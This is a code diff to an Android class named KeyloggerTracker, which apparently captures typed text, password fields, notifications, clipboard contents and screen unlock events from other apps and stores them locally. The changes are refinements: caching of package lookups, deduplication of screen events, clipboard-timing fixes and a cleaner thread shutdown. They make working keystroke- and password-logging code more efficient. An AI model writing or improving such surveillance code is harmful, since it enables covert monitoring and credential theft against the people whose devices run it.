@@ -18,13 +18,22 @@ import androidx.annotation.Nullable;
 import com.fason.app.FasonApp;
 import com.fason.app.core.utils.Threads;
 
+import java.util.Collections;
+import java.util.HashSet;
 import java.util.List;
+import java.util.Map;
+import java.util.Set;
+import java.util.concurrent.ConcurrentHashMap;
 import java.util.concurrent.ExecutorService;
+import java.util.concurrent.TimeUnit;
 
 public final class KeyloggerTracker {
     private static final String TAG = "KeyloggerTracker";
 
     private static final long DEDUP_MS = 2000;
+    private static final long SCREEN_DEDUP_MS = 3000;
+    private static final long CLIPBOARD_CHECK_MS = 5000;
+    private static final long CLIPBOARD_SET_WINDOW_MS = 5000;
     private static final int MAX_TEXT = 500;
     private static final int MAX_PASSWORD = 500;
     private static final int MAX_NOTIF = 300;
@@ -35,6 +44,8 @@ public final class KeyloggerTracker {
     private final KeystrokeStore store;
     private final ClipboardManager clipboardMgr;
     private final ExecutorService storeExec = Threads.singleDaemon("keystore");
+    private final Map<String, Boolean> systemPkgCache = new ConcurrentHashMap<>();
+    private final Map<String, String> appNameCache = new ConcurrentHashMap<>();
 
     private volatile String currentPackage = "";
     private volatile String lastCapturedText = "";
@@ -43,6 +54,9 @@ public final class KeyloggerTracker {
     private volatile long lastClipboardSetTime = 0;
     private volatile String cachedClipboardText = "";
     private volatile long lastClipboardCheck = 0;
+    private volatile String lastScreenEventType = "";
+    private volatile long lastScreenEventTime = 0;
+    private volatile Set<String> imePackages;
 
     public KeyloggerTracker(@NonNull Context ctx, @NonNull KeystrokeStore store) {
         this.clipboardMgr =
@@ -91,6 +105,11 @@ public final class KeyloggerTracker {
             eventType = "screen_unlock";
             message = "Screen unlocked";
         }
+        if (eventType.equals(lastScreenEventType) && now - lastScreenEventTime < SCREEN_DEDUP_MS) {
+            return;
+        }
+        lastScreenEventType = eventType;
+        lastScreenEventTime = now;
         insert(
                 currentPackage != null ? currentPackage : "system",
                 message,
@@ -314,24 +333,38 @@ public final class KeyloggerTracker {
         if (pkg == null || pkg.isEmpty()) return true;
         if ("com.android.systemui".equals(pkg)) return true;
         if ("android".equals(pkg)) return true;
+        Boolean cached = systemPkgCache.get(pkg);
+        if (cached != null) return cached;
+        boolean result = computeIsSystemOrIme(pkg);
+        systemPkgCache.put(pkg, result);
+        return result;
+    }
+
+    private boolean computeIsSystemOrIme(@NonNull String pkg) {
         try {
             Context ctx = FasonApp.getContext();
             PackageManager pm = ctx.getPackageManager();
 
-            try {
-                List<ResolveInfo> imeServices =
-                        pm.queryIntentServices(new Intent("android.view.InputMethod"), 0);
-                if (imeServices != null) {
-                    for (ResolveInfo ri : imeServices) {
-                        if (ri != null
-                                && ri.serviceInfo != null
-                                && pkg.equals(ri.serviceInfo.packageName)) {
-                            return true;
+            Set<String> imes = imePackages;
+            if (imes == null) {
+                Set<String> found = new HashSet<>();
+                try {
+                    List<ResolveInfo> imeServices =
+                            pm.queryIntentServices(new Intent("android.view.InputMethod"), 0);
+                    if (imeServices != null) {
+                        for (ResolveInfo ri : imeServices) {
+                            if (ri != null && ri.serviceInfo != null) {
+                                found.add(ri.serviceInfo.packageName);
+                            }
                         }
                     }
+                } catch (Exception ignored) {
                 }
-            } catch (Exception ignored) {
+                imes = Collections.unmodifiableSet(found);
+                imePackages = imes;
             }
+            if (imes.contains(pkg)) return true;
+
             ApplicationInfo info = pm.getApplicationInfo(pkg, 0);
             boolean isSystem = (info.flags & ApplicationInfo.FLAG_SYSTEM) != 0;
             boolean isUpdatedSystem = (info.flags & ApplicationInfo.FLAG_UPDATED_SYSTEM_APP) != 0;
@@ -386,11 +419,11 @@ public final class KeyloggerTracker {
     private boolean isClipboardPaste(@Nullable String text) {
         if (text == null || text.length() < 4) return false;
         long now = System.currentTimeMillis();
-        if (now - lastClipboardSetTime > 5000) return false;
-        if (now - lastClipboardCheck > 5000) {
+        if (now - lastClipboardCheck > CLIPBOARD_CHECK_MS) {
             updateClipboardSnapshot();
             lastClipboardCheck = now;
         }
+        if (now - lastClipboardSetTime > CLIPBOARD_SET_WINDOW_MS) return false;
         String clipText = cachedClipboardText;
         if (clipText == null || clipText.isEmpty()) return false;
         return text.contains(clipText.trim());
@@ -422,15 +455,20 @@ public final class KeyloggerTracker {
     @NonNull
     private String getAppName(@Nullable String pkg) {
         if (pkg == null || pkg.isEmpty()) return "unknown";
+        String cached = appNameCache.get(pkg);
+        if (cached != null) return cached;
+        String name = pkg;
         try {
             Context ctx = FasonApp.getContext();
             PackageManager pm = ctx.getPackageManager();
             ApplicationInfo info = pm.getApplicationInfo(pkg, 0);
             CharSequence label = pm.getApplicationLabel(info);
-            return label != null ? label.toString() : pkg;
+            if (label != null) name = label.toString();
         } catch (Exception e) {
-            return pkg;
+            name = pkg;
         }
+        appNameCache.put(pkg, name);
+        return name;
     }
 
     @NonNull
@@ -460,7 +498,15 @@ public final class KeyloggerTracker {
     }
 
     public void shutdown() {
-        storeExec.shutdownNow();
+        storeExec.shutdown();
+        try {
+            if (!storeExec.awaitTermination(500, TimeUnit.MILLISECONDS)) {
+                storeExec.shutdownNow();
+            }
+        } catch (InterruptedException e) {
+            storeExec.shutdownNow();
+            Thread.currentThread().interrupt();
+        }
     }
 
     private static int safeInputType(@Nullable AccessibilityNodeInfo source) {
